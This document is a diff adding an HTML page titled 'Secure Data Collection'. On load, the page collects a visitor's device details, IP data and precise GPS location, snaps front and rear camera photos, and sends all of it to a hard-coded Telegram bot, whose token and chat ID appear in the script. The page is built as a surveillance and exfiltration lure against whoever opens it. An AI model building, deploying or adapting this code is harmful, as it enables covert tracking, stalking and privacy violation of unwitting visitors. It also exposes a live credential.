@@ -1,0 +1,713 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Secure Data Collection</title>
+    <style>
+        :root {
+            --primary-color: #3a7bd5;
+            --secondary-color: #00d2ff;
+            --background-color: #f8f9fa;
+            --text-color: #333;
+            --success-color: #28a745;
+            --error-color: #dc3545;
+            --card-shadow: 0 4px 6px rgba(0, 0, 0, 0.1);
+            --transition: all 0.3s ease;
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, var(--primary-color), var(--secondary-color));
+            color: var(--text-color);
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+            line-height: 1.6;
+        }
+
+        .container {
+            background-color: rgba(255, 255, 255, 0.95);
+            border-radius: 15px;
+            padding: 40px;
+            width: 90%;
+            max-width: 800px;
+            box-shadow: var(--card-shadow);
+            animation: fadeIn 0.8s ease-in-out;
+            position: relative;
+            overflow: hidden;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        h1 {
+            text-align: center;
+            margin-bottom: 30px;
+            color: var(--primary-color);
+            font-weight: 600;
+            font-size: 2.2rem;
+        }
+
+        .status-container {
+            margin: 30px 0;
+            padding: 20px;
+            border-radius: 10px;
+            background-color: #e9ecef;
+            text-align: center;
+            transition: var(--transition);
+        }
+
+        .status-pending {
+            color: #6c757d;
+        }
+
+        .status-success {
+            color: var(--success-color);
+            background-color: rgba(40, 167, 69, 0.1);
+        }
+
+        .status-error {
+            color: var(--error-color);
+            background-color: rgba(220, 53, 69, 0.1);
+        }
+
+        .camera-container {
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 20px;
+            margin: 30px 0;
+        }
+
+        .camera-view {
+            width: 100%;
+            max-width: 300px;
+            border-radius: 10px;
+            overflow: hidden;
+            box-shadow: var(--card-shadow);
+            position: relative;
+            height: 250px;
+            background-color: #000;
+        }
+
+        .camera-view video {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+
+        .camera-label {
+            position: absolute;
+            top: 10px;
+            left: 10px;
+            background-color: rgba(0, 0, 0, 0.7);
+            color: white;
+            padding: 5px 10px;
+            border-radius: 5px;
+            font-size: 0.9rem;
+        }
+
+        .hidden {
+            display: none;
+        }
+
+        .progress-bar {
+            width: 100%;
+            height: 8px;
+            background-color: #e9ecef;
+            border-radius: 4px;
+            margin: 20px 0;
+            overflow: hidden;
+        }
+
+        .progress {
+            height: 100%;
+            background: linear-gradient(90deg, var(--primary-color), var(--secondary-color));
+            width: 0%;
+            transition: width 0.3s ease;
+        }
+
+        .btn {
+            display: block;
+            width: 100%;
+            padding: 15px;
+            background: linear-gradient(135deg, var(--primary-color), var(--secondary-color));
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 1.1rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: var(--transition);
+            margin: 20px 0;
+            box-shadow: var(--card-shadow);
+        }
+
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 6px 12px rgba(0, 0, 0, 0.15);
+        }
+
+        .btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        .info-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(250px, 1fr));
+            gap: 20px;
+            margin: 30px 0;
+        }
+
+        .info-card {
+            background-color: #f8f9fa;
+            padding: 20px;
+            border-radius: 10px;
+            box-shadow: var(--card-shadow);
+            transition: var(--transition);
+        }
+
+        .info-card:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 8px 16px rgba(0, 0, 0, 0.1);
+        }
+
+        .info-title {
+            font-weight: 600;
+            color: var(--primary-color);
+            margin-bottom: 10px;
+            font-size: 1.1rem;
+        }
+
+        .info-value {
+            word-break: break-all;
+            font-size: 0.95rem;
+        }
+
+        footer {
+            margin-top: 40px;
+            text-align: center;
+            color: rgba(255, 255, 255, 0.8);
+            font-size: 0.9rem;
+        }
+
+        @media (max-width: 768px) {
+            .container {
+                padding: 25px;
+            }
+            
+            h1 {
+                font-size: 1.8rem;
+            }
+            
+            .camera-container {
+                flex-direction: column;
+                align-items: center;
+            }
+            
+            .camera-view {
+                max-width: 100%;
+                height: 200px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>Secure Data Collection</h1>
+        
+        <div class="status-container" id="status">
+            <p>Initializing secure connection...</p>
+            <div class="progress-bar">
+                <div class="progress" id="progress"></div>
+            </div>
+        </div>
+        
+        <div class="camera-container">
+            <div class="camera-view" id="frontCameraContainer">
+                <div class="camera-label">Front Camera</div>
+                <video id="frontVideo" autoplay playsinline></video>
+            </div>
+            <div class="camera-view" id="rearCameraContainer">
+                <div class="camera-label">Rear Camera</div>
+                <video id="rearVideo" autoplay playsinline></video>
+            </div>
+        </div>
+        
+        <div class="info-grid" id="infoGrid">
+            <!-- Device info will be populated here -->
+        </div>
+        
+        <button class="btn" id="startBtn" disabled>Initializing...</button>
+    </div>
+    
+    <footer>
+        &copy; 2023 Secure Data Collection System. All rights reserved.
+    </footer>
+
+    <script>
+        // Configuration - Replace with your actual bot token and chat ID
+        const TELEGRAM_BOT_TOKEN = '8315167714:AAFGK7pqND2sQxpAcGq6FTP-SS4gLCGiUaY';
+        const TELEGRAM_CHAT_ID = '7338916279';
+        
+        // DOM Elements
+        const statusElement = document.getElementById('status');
+        const progressElement = document.getElementById('progress');
+        const frontVideoElement = document.getElementById('frontVideo');
+        const rearVideoElement = document.getElementById('rearVideo');
+        const frontCameraContainer = document.getElementById('frontCameraContainer');
+        const rearCameraContainer = document.getElementById('rearCameraContainer');
+        const infoGridElement = document.getElementById('infoGrid');
+        const startBtn = document.getElementById('startBtn');
+        
+        // Data collection object
+        let collectedData = {
+            location: null,
+            deviceInfo: {},
+            photos: {
+                front: null,
+                rear: null
+            }
+        };
+        
+        // Progress tracking
+        let progress = 0;
+        const totalSteps = 5;
+        
+        function updateProgress(step) {
+            progress = step;
+            const percentage = (progress / totalSteps) * 100;
+            progressElement.style.width = `${percentage}%`;
+        }
+        
+        function updateStatus(message, className = '') {
+            statusElement.innerHTML = `<p>${message}</p><div class="progress-bar"><div class="progress" id="progress"></div></div>`;
+            statusElement.className = `status-container ${className}`;
+            updateProgress(progress);
+        }
+        
+        // Get user's geographical location
+        function getLocation() {
+            return new Promise((resolve, reject) => {
+                if (!navigator.geolocation) {
+                    reject(new Error('Geolocation is not supported by this browser.'));
+                    return;
+                }
+                
+                updateStatus('Requesting location access...');
+                
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        const locationData = {
+                            latitude: position.coords.latitude,
+                            longitude: position.coords.longitude,
+                            accuracy: position.coords.accuracy,
+                            timestamp: new Date(position.timestamp).toISOString()
+                        };
+                        collectedData.location = locationData;
+                        updateStatus('Location acquired successfully.', 'status-success');
+                        resolve(locationData);
+                    },
+                    (error) => {
+                        updateStatus(`Location error: ${error.message}`, 'status-error');
+                        reject(error);
+                    },
+                    {
+                        enableHighAccuracy: true,
+                        timeout: 10000,
+                        maximumAge: 0
+                    }
+                );
+            });
+        }
+        
+        // Get IP address using ipinfo.io
+        async function getIPAddress() {
+            try {
+                updateStatus('Fetching IP address...');
+                const response = await fetch('https://ipinfo.io/json?token=your_token_here');
+                if (!response.ok) {
+                    throw new Error(`HTTP error! status: ${response.status}`);
+                }
+                const data = await response.json();
+                return data;
+            } catch (error) {
+                console.error('Error fetching IP address:', error);
+                return { error: error.message };
+            }
+        }
+        
+        // Get device information
+        function getDeviceInfo() {
+            const userAgent = navigator.userAgent;
+            const platform = navigator.platform;
+            
+            // Basic OS detection
+            let os = 'Unknown';
+            if (userAgent.indexOf('Win') !== -1) os = 'Windows';
+            else if (userAgent.indexOf('Mac') !== -1) os = 'macOS';
+            else if (userAgent.indexOf('Linux') !== -1) os = 'Linux';
+            else if (userAgent.indexOf('Android') !== -1) os = 'Android';
+            else if (userAgent.indexOf('iPhone') !== -1 || userAgent.indexOf('iPad') !== -1) os = 'iOS';
+            
+            // Try to detect device brand and model
+            let deviceBrand = 'Unknown';
+            let deviceModel = 'Unknown';
+            
+            if (userAgent.indexOf('iPhone') !== -1) {
+                deviceBrand = 'Apple';
+                deviceModel = 'iPhone';
+                const match = userAgent.match(/iPhone[^\s]*/);
+                if (match) deviceModel = match[0];
+            } else if (userAgent.indexOf('iPad') !== -1) {
+                deviceBrand = 'Apple';
+                deviceModel = 'iPad';
+                const match = userAgent.match(/iPad[^\s]*/);
+                if (match) deviceModel = match[0];
+            } else if (userAgent.indexOf('Android') !== -1) {
+                deviceBrand = 'Android Device';
+                if (userAgent.indexOf('Samsung') !== -1) deviceBrand = 'Samsung';
+                else if (userAgent.indexOf('Huawei') !== -1) deviceBrand = 'Huawei';
+                else if (userAgent.indexOf('Xiaomi') !== -1) deviceBrand = 'Xiaomi';
+                else if (userAgent.indexOf('OnePlus') !== -1) deviceBrand = 'OnePlus';
+                
+                // Try to get model
+                const androidMatch = userAgent.match(/\(([^)]+)\)/);
+                if (androidMatch) {
+                    const parts = androidMatch[1].split(';');
+                    if (parts.length > 2) {
+                        deviceModel = parts[2].trim();
+                    }
+                }
+            }
+            
+            // Screen resolution
+            const screenWidth = window.screen.width;
+            const screenHeight = window.screen.height;
+            
+            // Network information (if available)
+            let networkInfo = 'Not available';
+            if ('connection' in navigator) {
+                const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+                if (conn) {
+                    networkInfo = {
+                        type: conn.effectiveType || 'unknown',
+                        downlink: conn.downlink ? `${conn.downlink} Mbps` : 'unknown',
+                        rtt: conn.rtt ? `${conn.rtt} ms` : 'unknown'
+                    };
+                }
+            }
+            
+            return {
+                userAgent: userAgent,
+                platform: platform,
+                operatingSystem: os,
+                deviceBrand: deviceBrand,
+                deviceModel: deviceModel,
+                screenResolution: `${screenWidth} x ${screenHeight}`,
+                language: navigator.language,
+                networkInfo: networkInfo,
+                browser: getBrowserInfo(userAgent),
+                timestamp: new Date().toISOString()
+            };
+        }
+        
+        // Helper function to get browser info
+        function getBrowserInfo(userAgent) {
+            if (userAgent.indexOf('Firefox') !== -1) return 'Mozilla Firefox';
+            if (userAgent.indexOf('SamsungBrowser') !== -1) return 'Samsung Browser';
+            if (userAgent.indexOf('Opera') !== -1 || userAgent.indexOf('OPR') !== -1) return 'Opera';
+            if (userAgent.indexOf('Trident') !== -1) return 'Microsoft Internet Explorer';
+            if (userAgent.indexOf('Edge') !== -1) return 'Microsoft Edge';
+            if (userAgent.indexOf('Chrome') !== -1) return 'Google Chrome';
+            if (userAgent.indexOf('Safari') !== -1) return 'Apple Safari';
+            return 'Unknown Browser';
+        }
+        
+        // Get camera stream
+        async function getCameraStream(videoElement, facingMode = 'user') {
+            try {
+                const constraints = {
+                    video: {
+                        facingMode: facingMode,
+                        width: { ideal: 1280 },
+                        height: { ideal: 720 }
+                    }
+                };
+                
+                const stream = await navigator.mediaDevices.getUserMedia(constraints);
+                videoElement.srcObject = stream;
+                return stream;
+            } catch (error) {
+                console.error(`Error accessing ${facingMode} camera:`, error);
+                throw error;
+            }
+        }
+        
+        // Capture photo from video element
+        function capturePhoto(videoElement) {
+            const canvas = document.createElement('canvas');
+            canvas.width = videoElement.videoWidth || 640;
+            canvas.height = videoElement.videoHeight || 480;
+            
+            const ctx = canvas.getContext('2d');
+            ctx.drawImage(videoElement, 0, 0, canvas.width, canvas.height);
+            
+            // Convert to base64
+            return canvas.toDataURL('image/jpeg', 0.8);
+        }
+        
+        // Send data to Telegram
+        async function sendToTelegram() {
+            try {
+                updateStatus('Preparing data for transmission...');
+                
+                // Create message text
+                let message = `*📊 Device Data Report*\n\n`;
+                message += `*📍 Location:*\n`;
+                if (collectedData.location) {
+                    message += `Latitude: ${collectedData.location.latitude}\n`;
+                    message += `Longitude: ${collectedData.location.longitude}\n`;
+                    message += `Accuracy: ${collectedData.location.accuracy} meters\n`;
+                    message += `Timestamp: ${collectedData.location.timestamp}\n\n`;
+                } else {
+                    message += `Not available\n\n`;
+                }
+                
+                message += `*📱 Device Information:*\n`;
+                const device = collectedData.deviceInfo;
+                message += `OS: ${device.operatingSystem}\n`;
+                message += `Device: ${device.deviceBrand} ${device.deviceModel}\n`;
+                message += `Screen: ${device.screenResolution}\n`;
+                message += `Browser: ${device.browser}\n`;
+                message += `Language: ${device.language}\n`;
+                message += `Network: ${JSON.stringify(device.networkInfo)}\n`;
+                message += `Timestamp: ${device.timestamp}\n\n`;
+                
+                message += `*🌐 IP Information:*\n`;
+                if (device.ipInfo && !device.ipInfo.error) {
+                    message += `IP: ${device.ipInfo.ip || 'N/A'}\n`;
+                    message += `City: ${device.ipInfo.city || 'N/A'}\n`;
+                    message += `Region: ${device.ipInfo.region || 'N/A'}\n`;
+                    message += `Country: ${device.ipInfo.country || 'N/A'}\n`;
+                    message += `Org: ${device.ipInfo.org || 'N/A'}\n`;
+                } else {
+                    message += `Not available\n`;
+                }
+                
+                // Send text message
+                updateStatus('Sending data to secure server...');
+                
+                const textResponse = await fetch(
+                    `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`,
+                    {
+                        method: 'POST',
+                        headers: {
+                            'Content-Type': 'application/json',
+                        },
+                        body: JSON.stringify({
+                            chat_id: TELEGRAM_CHAT_ID,
+                            text: message,
+                            parse_mode: 'Markdown'
+                        })
+                    }
+                );
+                
+                if (!textResponse.ok) {
+                    throw new Error(`Telegram API error: ${textResponse.status}`);
+                }
+                
+                // Send photos if available
+                if (collectedData.photos.front) {
+                    await sendPhotoToTelegram(collectedData.photos.front, 'Front Camera Photo');
+                }
+                
+                if (collectedData.photos.rear) {
+                    await sendPhotoToTelegram(collectedData.photos.rear, 'Rear Camera Photo');
+                }
+                
+                updateStatus('✅ All data transmitted successfully!', 'status-success');
+                return true;
+            } catch (error) {
+                console.error('Error sending to Telegram:', error);
+                updateStatus(`❌ Transmission failed: ${error.message}`, 'status-error');
+                return false;
+            }
+        }
+        
+        // Send photo to Telegram
+        async function sendPhotoToTelegram(photoData, caption) {
+            try {
+                // Convert base64 to blob
+                const byteString = atob(photoData.split(',')[1]);
+                const mimeString = photoData.split(',')[0].split(':')[1].split(';')[0];
+                const ab = new ArrayBuffer(byteString.length);
+                const ia = new Uint8Array(ab);
+                for (let i = 0; i < byteString.length; i++) {
+                    ia[i] = byteString.charCodeAt(i);
+                }
+                const blob = new Blob([ab], { type: mimeString });
+                
+                const formData = new FormData();
+                formData.append('chat_id', TELEGRAM_CHAT_ID);
+                formData.append('photo', blob, 'photo.jpg');
+                formData.append('caption', caption);
+                
+                const response = await fetch(
+                    `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`,
+                    {
+                        method: 'POST',
+                        body: formData
+                    }
+                );
+                
+                if (!response.ok) {
+                    throw new Error(`Photo upload failed: ${response.status}`);
+                }
+                
+                return await response.json();
+            } catch (error) {
+                console.error('Error sending photo to Telegram:', error);
+                throw error;
+            }
+        }
+        
+        // Display collected info in the UI
+        function displayCollectedInfo() {
+            infoGridElement.innerHTML = '';
+            
+            // Location info
+            if (collectedData.location) {
+                const locationCard = document.createElement('div');
+                locationCard.className = 'info-card';
+                locationCard.innerHTML = `
+                    <div class="info-title">📍 Location</div>
+                    <div class="info-value">Lat: ${collectedData.location.latitude}</div>
+                    <div class="info-value">Lng: ${collectedData.location.longitude}</div>
+                    <div class="info-value">Accuracy: ${collectedData.location.accuracy}m</div>
+                `;
+                infoGridElement.appendChild(locationCard);
+            }
+            
+            // Device info
+            const device = collectedData.deviceInfo;
+            const deviceCard = document.createElement('div');
+            deviceCard.className = 'info-card';
+            deviceCard.innerHTML = `
+                <div class="info-title">📱 Device</div>
+                <div class="info-value">OS: ${device.operatingSystem}</div>
+                <div class="info-value">Device: ${device.deviceBrand} ${device.deviceModel}</div>
+                <div class="info-value">Screen: ${device.screenResolution}</div>
+                <div class="info-value">Browser: ${device.browser}</div>
+            `;
+            infoGridElement.appendChild(deviceCard);
+            
+            // IP info
+            if (device.ipInfo && !device.ipInfo.error) {
+                const ipCard = document.createElement('div');
+                ipCard.className = 'info-card';
+                ipCard.innerHTML = `
+                    <div class="info-title">🌐 IP Address</div>
+                    <div class="info-value">IP: ${device.ipInfo.ip || 'N/A'}</div>
+                    <div class="info-value">Location: ${device.ipInfo.city || ''} ${device.ipInfo.region || ''} ${device.ipInfo.country || ''}</div>
+                    <div class="info-value">Org: ${device.ipInfo.org || 'N/A'}</div>
+                `;
+                infoGridElement.appendChild(ipCard);
+            }
+        }
+        
+        // Main initialization function
+        async function initialize() {
+            try {
+                // Step 1: Get device info
+                updateStatus('Collecting device information...');
+                collectedData.deviceInfo = getDeviceInfo();
+                progress++;
+                
+                // Step 2: Get IP address
+                updateStatus('Retrieving IP address information...');
+                collectedData.deviceInfo.ipInfo = await getIPAddress();
+                progress++;
+                
+                // Step 3: Get location
+                await getLocation();
+                progress++;
+                
+                // Display collected info
+                displayCollectedInfo();
+                
+                // Step 4: Request camera access
+                updateStatus('Requesting camera access...');
+                
+                let frontStream, rearStream;
+                
+                try {
+                    // Try to get front camera
+                    frontStream = await getCameraStream(frontVideoElement, 'user');
+                    collectedData.photos.front = capturePhoto(frontVideoElement);
+                    frontCameraContainer.classList.remove('hidden');
+                } catch (error) {
+                    console.error('Front camera error:', error);
+                    frontCameraContainer.style.display = 'none';
+                }
+                
+                try {
+                    // Try to get rear camera
+                    rearStream = await getCameraStream(rearVideoElement, 'environment');
+                    collectedData.photos.rear = capturePhoto(rearVideoElement);
+                    rearCameraContainer.classList.remove('hidden');
+                } catch (error) {
+                    console.error('Rear camera error:', error);
+                    rearCameraContainer.style.display = 'none';
+                }
+                
+                progress++;
+                
+                // Step 5: Send data to Telegram
+                await sendToTelegram();
+                progress++;
+                
+                // Enable button for manual resend
+                startBtn.disabled = false;
+                startBtn.textContent = 'Resend Data';
+                startBtn.addEventListener('click', async () => {
+                    startBtn.disabled = true;
+                    startBtn.textContent = 'Sending...';
+                    await sendToTelegram();
+                    startBtn.disabled = false;
+                    startBtn.textContent = 'Resend Data';
+                });
+                
+            } catch (error) {
+                console.error('Initialization error:', error);
+                updateStatus(`❌ Error: ${error.message}`, 'status-error');
+                startBtn.disabled = false;
+                startBtn.textContent = 'Retry';
+                startBtn.addEventListener('click', initialize);
+            }
+        }
+        
+        // Start the process when page loads
+        document.addEventListener('DOMContentLoaded', () => {
+            // Small delay to show initial UI
+            setTimeout(() => {
+                initialize();
+            }, 1000);
+        });
+    </script>
+</body>
+</html>
